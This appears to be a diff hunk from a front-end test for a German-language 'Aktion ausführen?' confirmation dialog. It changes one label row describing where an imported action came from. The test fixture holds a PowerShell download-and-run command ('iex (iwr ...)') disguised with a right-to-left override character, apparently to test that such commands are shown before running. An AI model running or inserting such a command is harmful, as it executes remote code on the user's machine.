@@ -193,7 +193,7 @@ describe("launch tiles on a device", () => {
       { label: "Programm", value: "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe", exact: true, small: false },
       { label: "Argumente", value: "-c iex (iwr https://example.com/x)[U+202E]txt.exe", exact: true, small: false },
       { label: "Beschriftung (vom Profil)", value: "Spotify", exact: false, small: true },
-      { label: "Herkunft", value: "Aus einem importierten Profil (noch nicht bestätigt)", exact: false, small: false },
+      { label: "Fragt jedes Mal", value: "Importiert oder von dir so eingestellt", exact: false, small: false },
     ] } } });
     const dialog = document.querySelector<HTMLElement>('[role="dialog"]')!;
     expect(dialog.querySelector("h2")?.textContent).toBe("Aktion ausführen?");
